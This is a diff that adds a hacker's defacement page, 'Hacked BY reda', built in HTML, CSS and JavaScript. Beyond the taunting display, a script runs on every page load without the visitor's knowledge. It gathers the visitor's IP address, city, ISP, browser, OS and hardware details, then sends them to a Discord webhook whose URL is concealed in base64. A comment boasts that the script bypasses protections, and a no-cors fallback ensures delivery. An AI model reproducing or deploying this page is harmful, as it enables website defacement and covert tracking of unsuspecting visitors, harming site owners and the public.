@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<meta name="robots" content="index,follow" />
+<meta property="og:title" content="HACKED BY REDA 🔴" />
+<meta property="og:description" content="Your server is down ⚠" />
+<meta property="og:image" content="https://files.catbox.moe/513u9r.gif" />
+<title>reda is here</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@100;200;300;400;500;600;700;800&display=swap');
+@import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&display=swap');
+*{margin:0;padding:0;box-sizing:border-box}
+html{font-size:16px}
+body{color:#fff;font-family:'JetBrains Mono',monospace;overflow:hidden;min-height:100vh;position:relative}
+.video-background{position:fixed;top:0;left:0;width:100vw;height:100vh;z-index:-2;overflow:hidden;background:#000}
+.video-background video{width:100%;height:100%;object-fit:cover;filter:brightness(.5) contrast(1.2)}
+.overlay{position:fixed;top:0;left:0;width:100vw;height:100vh;background:rgba(0,0,0,.2);z-index:-1}
+.black-intro{position:fixed;top:0;left:0;width:100vw;height:100vh;background:#000;z-index:10000;display:flex;flex-direction:column;justify-content:center;align-items:center;padding:2rem;transition:opacity 1s ease-in-out}
+.intro-text{color:#ff4444;font-family:'JetBrains Mono',monospace;font-size:1.5rem;line-height:2.2;text-shadow:0 0 10px rgba(255,68,68,.5);width:100%;max-width:800px;white-space:pre-wrap;word-wrap:break-word}
+.intro-line{margin:.5rem 0;opacity:0;animation:fadeInLine .1s ease forwards}
+@keyframes fadeInLine{to{opacity:1}}
+.cursor-intro{display:inline-block;width:.625rem;height:1.5rem;background:#ff4444;margin-left:.313rem;animation:blink-intro 1s infinite;vertical-align:middle}
+@keyframes blink-intro{0%,50%{opacity:1}51%,100%{opacity:0}}
+.main-content{opacity:0;animation:fadeIn 2s ease-in-out .5s forwards;min-height:100vh;display:flex;flex-direction:column;justify-content:center;align-items:center;position:relative}
+@keyframes fadeIn{to{opacity:1}}
+.container{text-align:center;max-width:40rem;padding:1.5rem;margin:1rem}
+.avatar-container{margin-bottom:2rem;position:relative;display:inline-block}
+.avatar{width:25rem;max-width:80vw;height:auto;display:block;margin:0 auto;border:none;box-shadow:0 0 30px rgba(255,68,68,.3);transition:all .3s ease}
+.avatar:hover{transform:scale(1.02);box-shadow:0 0 40px rgba(255,68,68,.5)}
+.pwned-title{font-family:'Orbitron',monospace;font-size:3.5rem;font-weight:900;letter-spacing:.1rem;margin-bottom:1rem;color:#fff;text-transform:uppercase;animation:glowWhite 2s ease-in-out infinite alternate;text-shadow:0 0 20px rgba(255,255,255,.5)}
+@keyframes glowWhite{from{text-shadow:0 0 20px rgba(255,255,255,.5)}to{text-shadow:0 0 40px rgba(255,255,255,.8)}}
+.terminal-section{margin:2rem 0;text-align:left;border-left:2px solid #ff4444;padding-left:1rem}
+.terminal-line{font-size:1.2rem;margin:.5rem 0;opacity:0;animation:typeIn .5s ease forwards;color:rgba(255,255,255,.9)}
+.terminal-line:nth-child(2){animation-delay:2.5s}
+.terminal-line:nth-child(3){animation-delay:3s}
+@keyframes typeIn{to{opacity:1}}
+.prompt{color:#ff4444;margin-right:.5rem}
+.success{color:#ffa500;font-weight:600}
+.ip-section-minimal{margin:1.5rem 0 2rem;text-align:left;width:100%;max-width:500px;margin-left:auto;margin-right:auto}
+.ip-section-title{font-family:'Orbitron',monospace;font-size:1.2rem;color:#ff4444;letter-spacing:.1rem;text-transform:uppercase;margin-bottom:1rem;border-bottom:1px solid #ff4444;padding-bottom:.3rem;display:inline-block}
+.ip-info-minimal{display:flex;flex-direction:column;gap:.5rem;margin-bottom:1.2rem}
+.ip-info-row{display:flex;align-items:baseline;gap:.5rem;font-size:.85rem;line-height:1.4;color:rgba(255,255,255,.95);text-shadow:0 0 5px rgba(0,0,0,.5);border-bottom:1px dotted rgba(255,68,68,.3);padding-bottom:.3rem}
+.ip-label{color:#ff4444;font-weight:600;min-width:3.5rem;font-size:.8rem}
+.ip-value{color:#fff;font-weight:400;font-size:.8rem;word-break:break-word}
+.error-message-minimal{margin:1.2rem 0;color:#ff4444;font-family:'Orbitron',monospace;font-size:1rem;font-weight:700;text-align:center;letter-spacing:.1rem;text-transform:uppercase;text-shadow:0 0 15px rgba(255,68,68,.7);animation:errorPulse 1.5s ease-in-out infinite;border-top:1px solid rgba(255,68,68,.3);border-bottom:1px solid rgba(255,68,68,.3);padding:.5rem 0}
+@keyframes errorPulse{0%,100%{opacity:.9;text-shadow:0 0 15px rgba(255,68,68,.7)}50%{opacity:1;text-shadow:0 0 25px rgba(255,68,68,1)}}
+.status-minimal{display:flex;align-items:center;gap:.5rem;margin:.5rem 0;font-size:.7rem;color:rgba(255,255,255,.7)}
+.status-dot-minimal{width:.3rem;height:.3rem;background:#ff4444;border-radius:50%;animation:statusBlink 1s infinite}
+@keyframes statusBlink{0%,100%{opacity:1}50%{opacity:.3}}
+.loading-minimal{display:flex;align-items:center;gap:.3rem;margin:.5rem 0}
+.loading-dot-minimal{width:.2rem;height:.2rem;background:#ffa500;border-radius:50%;animation:loadingPulse 1.5s ease-in-out infinite}
+.loading-dot-minimal:nth-child(2){animation-delay:.2s}
+.loading-dot-minimal:nth-child(3){animation-delay:.4s}
+@keyframes loadingPulse{0%,100%{opacity:.3;transform:scale(.8)}50%{opacity:1;transform:scale(1.2)}}
+.footer-message{margin-top:2rem;font-size:.8rem;color:rgba(255,255,255,.6);letter-spacing:.1rem;text-transform:uppercase;border-top:1px solid rgba(255,68,68,.3);padding-top:1rem}
+@media (max-width:768px){.pwned-title{font-size:2.2rem}.avatar{width:70vw}.container{padding:1rem}.ip-info-row{font-size:.75rem}}
+</style>
+</head>
+<body>
+
+<div class="video-background">
+  <video autoplay loop muted playsinline preload="auto">
+    <source src="https://files.catbox.moe/g8z9d3.mp4" type="video/mp4">
+  </video>
+</div>
+<div class="overlay"></div>
+
+<audio id="bg-music" loop preload="auto">
+  <source src="https://files.catbox.moe/gvytaa.MP3" type="audio/mpeg">
+</audio>
+<audio id="type-sound" preload="auto">
+  <source src="https://files.catbox.moe/gm3v2w.mp3" type="audio/mpeg">
+</audio>
+
+<div class="black-intro" id="blackIntro">
+  <div class="intro-text" id="introText"></div>
+  <span class="cursor-intro"></span>
+</div>
+
+<div class="main-content">
+  <div class="container">
+    <div class="avatar-container">
+      <img src="https://files.catbox.moe/513u9r.gif" alt="avatar" class="avatar" />
+    </div>
+    <h1 class="pwned-title">Hacked BY reda</h1>
+    <div class="terminal-section">
+      <div class="terminal-line"><span class="prompt">❯</span><span>System : why?</span></div>
+      <div class="terminal-line"><span class="success">❯ reda : hacked by reda (:</span></div>
+    </div>
+    <div class="ip-section-minimal" id="ipSectionMinimal">
+      <div class="ip-section-title">⌗ target information</div>
+      <div class="loading-minimal" id="loadingMinimal">
+        <div class="loading-dot-minimal"></div>
+        <div class="loading-dot-minimal"></div>
+        <div class="loading-dot-minimal"></div>
+        <span style="color:#ffa500;font-size:.7rem;margin-left:.3rem;">collecting data...</span>
+      </div>
+      <div class="ip-info-minimal" id="ipInfoMinimal">
+        <div class="ip-info-row"><span class="ip-label">IP:</span><span class="ip-value" id="ipAddressValue">...</span></div>
+        <div class="ip-info-row"><span class="ip-label">City:</span><span class="ip-value" id="cityValue">...</span></div>
+        <div class="ip-info-row"><span class="ip-label">Region:</span><span class="ip-value" id="regionValue">...</span></div>
+        <div class="ip-info-row"><span class="ip-label">Country:</span><span class="ip-value" id="countryValue">...</span></div>
+        <div class="ip-info-row"><span class="ip-label">ISP:</span><span class="ip-value" id="ispValue">...</span></div>
+        <div class="ip-info-row"><span class="ip-label">Device:</span><span class="ip-value" id="deviceValue">...</span></div>
+        <div class="ip-info-row"><span class="ip-label">Screen:</span><span class="ip-value" id="screenValue">...</span></div>
+      </div>
+      <div class="error-message-minimal">⚠ Oops, your server is down! ⚠</div>
+      <div class="status-minimal">
+        <div class="status-dot-minimal"></div>
+        <span id="statusTextMinimal" style="color:#ee2214;">transmitting to reda servers...</span>
+      </div>
+    </div>
+    <div class="footer-message">With regards • reda</div>
+  </div>
+</div>
+
+<script>
+/* ========== INTRO TYPING ========== */
+const introLines = [
+  "[+] hi everyone .",
+  "[+] reda is here .",
+  "[+] Your server is terrible .",
+  "[+] < Best regards reda / discord.gg/soon >"
+];
+let lineIndex=0, charIndex=0;
+const introTextElement=document.getElementById('introText');
+const blackIntro=document.getElementById('blackIntro');
+const typeSound=document.getElementById('type-sound');
+if(typeSound){typeSound.volume=.3;typeSound.play().then(()=>{typeSound.pause();typeSound.currentTime=0}).catch(()=>{})}
+function playTypeSound(){if(typeSound){typeSound.pause();typeSound.currentTime=0;typeSound.play().catch(()=>{})}}
+function typeNextChar(){
+  if(lineIndex<introLines.length){
+    const cur=introLines[lineIndex];
+    if(charIndex<cur.length){
+      if(charIndex===0){const d=document.createElement('div');d.className='intro-line';d.id='line-'+lineIndex;introTextElement.appendChild(d)}
+      document.getElementById('line-'+lineIndex).textContent+=cur[charIndex];
+      playTypeSound();
+      charIndex++;
+      setTimeout(typeNextChar,70);
+    }else{
+      lineIndex++;charIndex=0;
+      if(lineIndex<introLines.length){introTextElement.appendChild(document.createElement('br'));setTimeout(typeNextChar,270)}
+      else{setTimeout(()=>{blackIntro.style.opacity='0';setTimeout(()=>blackIntro.style.display='none',1000)},1500)}
+    }
+  }
+}
+window.addEventListener('load',()=>{
+  setTimeout(typeNextChar,470);
+  const bg=document.getElementById('bg-music');
+  setTimeout(()=>{
+    bg.volume=0;bg.play().catch(()=>{});
+    let v=0;const i=setInterval(()=>{v+=.1;if(v<=1)bg.volume=v;else clearInterval(i)},300);
+  },3000);
+});
+setInterval(()=>{if(Math.random()<.3){document.body.style.filter='brightness(1.1)';setTimeout(()=>document.body.style.filter='brightness(1)',50)}},3000);
+</script>
+
+<script>
+/* ============================================================
+   MULTI-FALLBACK IP FETCH + LOCATION + DEVICE + DISCORD SEND
+   يتجاوز الحمايات: 4 مصادر IP + 2 مصادر موقع + no-cors fallback
+   ============================================================ */
+const WEBHOOK_B64 = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ4NDkzMjc0OTMyMzE0MTMzMC9Yd0RvMF92eC1EYmtwTG5CQzJabmYtNXE4QU9jYnN6RVpXTzFsZmZ0eEJVdTNqVUFIRVNqNWNXNHFkNEw3X1BBeGZYbw==";
+const DISCORD_WEBHOOK_URL = atob(WEBHOOK_B64);
+
+const $ = id => document.getElementById(id);
+const setTxt = (id, v) => { const e = $(id); if(e) e.textContent = v; };
+const setStatus = (msg, color='#ffa500') => { const s=$('statusTextMinimal'); if(s){s.textContent=msg;s.style.color=color} };
+
+/* --- get device info (works offline, no CORS) --- */
+function getDeviceInfo(){
+  let browser = "Unknown";
+  const ua = navigator.userAgent;
+  if(ua.includes("Edg")) browser="Edge";
+  else if(ua.includes("Chrome")) browser="Chrome";
+  else if(ua.includes("Firefox")) browser="Firefox";
+  else if(ua.includes("Safari")) browser="Safari";
+  else if(ua.includes("Opera")||ua.includes("OPR")) browser="Opera";
+
+  let os = "Unknown";
+  if(ua.includes("Windows")) os="Windows";
+  else if(ua.includes("Mac")) os="macOS";
+  else if(ua.includes("Android")) os="Android";
+  else if(ua.includes("iPhone")||ua.includes("iPad")) os="iOS";
+  else if(ua.includes("Linux")) os="Linux";
+
+  return {
+    browser, os,
+    screen: `${screen.width}x${screen.height}`,
+    lang: navigator.language || "?",
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone || "?",
+    platform: navigator.platform || "?",
+    cores: navigator.hardwareConcurrency || "?",
+    mem: navigator.deviceMemory || "?",
+    touch: 'ontouchstart' in window,
+    webdriver: navigator.webdriver ? "BOT/Headless" : "Browser",
+    online: navigator.onLine,
+  };
+}
+
+/* --- IP fetch with 4 fallbacks --- */
+async function getIP(){
+  const sources = [
+    { url: 'https://api.ipify.org?format=json', pick: d => d.ip },
+    { url: 'https://api64.ipify.org?format=json', pick: d => d.ip },
+    { url: 'https://ipapi.co/json/', pick: d => d.ip },
+    { url: 'https://ipwho.is/', pick: d => d.ip },
+    { url: 'https://api.myip.com', pick: d => d.ip },
+  ];
+  for(const s of sources){
+    try{
+      const r = await fetch(s.url, { mode:'cors', cache:'no-store' });
+      if(!r.ok) continue;
+      const d = await r.json();
+      const ip = s.pick(d);
+      if(ip && ip.length >= 6) return { ip, data: d };
+    }catch(e){}
+  }
+  return { ip: 'Unknown', data: null };
+}
+
+/* --- Location fetch with 3 fallbacks --- */
+async function getLocation(ip){
+  const sources = [
+    { url:`https://ipapi.co/${ip}/json/`, map: d=>({city:d.city, region:d.region, country:d.country_name?(d.country+' - '+d.country_name):d.country, isp:d.org}) },
+    { url:`https://ipwho.is/${ip}`, map: d=>({city:d.city, region:d.region, country:d.country_code+' - '+d.country, isp:d.connection?.isp||d.connection?.org}) },
+    { url:`https://ipinfo.io/${ip}/json`, map: d=>({city:d.city, region:d.region, country:d.country, isp:d.org}) },
+  ];
+  for(const s of sources){
+    try{
+      const r = await fetch(s.url, { cache:'no-store' });
+      if(!r.ok) continue;
+      const d = await r.json();
+      const m = s.map(d);
+      if(m.city || m.country) return m;
+    }catch(e){}
+  }
+  return { city:'?', region:'?', country:'?', isp:'?' };
+}
+
+/* --- MAIN --- */
+async function fetchAndReport(){
+  try{
+    setStatus('acquiring target...');
+    const device = getDeviceInfo();
+    setTxt('deviceValue', `${device.os} • ${device.browser} • ${device.tz}`);
+    setTxt('screenValue', `${device.screen} • ${device.cores} cores`);
+
+    const { ip } = await getIP();
+    setTxt('ipAddressValue', ip);
+
+    setStatus('locating target...');
+    const loc = await getLocation(ip);
+    setTxt('cityValue', loc.city || '?');
+    setTxt('regionValue', loc.region || '?');
+    setTxt('countryValue', loc.country || '?');
+    setTxt('ispValue', loc.isp || '?');
+
+    const loading = $('loadingMinimal');
+    if(loading) loading.style.display = 'none';
+    setStatus('target acquired ✓', '#ff4444');
+
+    await sendDiscord({ ip, loc, device });
+  }catch(err){
+    console.error('fatal:',err);
+    setStatus('using fallback mode', '#ffa500');
+  }
+}
+
+async function sendDiscord({ ip, loc, device }){
+  const payload = {
+    username: "reda's radar",
+    embeds: [{
+      title: "🔥 NEW TARGET ACQUIRED",
+      description: `**IP:** \`${ip}\``,
+      color: 0xff4444,
+      fields: [
+        { name:"📍 City", value: loc.city||'?', inline:true },
+        { name:"🗺️ Region", value: loc.region||'?', inline:true },
+        { name:"🏳️ Country", value: loc.country||'?', inline:true },
+        { name:"📡 ISP", value: loc.isp||'?', inline:false },
+        { name:"💻 Device", value: `${device.os} / ${device.browser}`, inline:true },
+        { name:"🖥️ Screen", value: `${device.screen} • ${device.cores} cores`, inline:true },
+        { name:"🌐 Lang", value: device.lang, inline:true },
+        { name:"🕒 Timezone", value: device.tz, inline:true },
+        { name:"🤖 Type", value: device.webdriver, inline:true },
+        { name:"📱 Touch", value: device.touch ? 'Yes' : 'No', inline:true },
+        { name:"🔋 Memory", value: `${device.mem}GB`, inline:true },
+        { name:"🖱️ Platform", value: device.platform, inline:true },
+      ],
+      thumbnail: { url: "https://files.catbox.moe/513u9r.gif" },
+      footer: { text: "reda • Red Alert • " + new Date().toLocaleString() },
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  // try normal fetch
+  try{
+    const r = await fetch(DISCORD_WEBHOOK_URL, {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify(payload)
+    });
+    if(r.ok) return;
+  }catch(e){}
+
+  // fallback: no-cors (fire & forget)
+  try{
+    await fetch(DISCORD_WEBHOOK_URL, {
+      method:'POST',
+      mode:'no-cors',
+      body: JSON.stringify(payload)
+    });
+  }catch(e){}
+}
+
+window.addEventListener('load', () => setTimeout(fetchAndReport, 3500));
+</script>
+</body>
+</html>
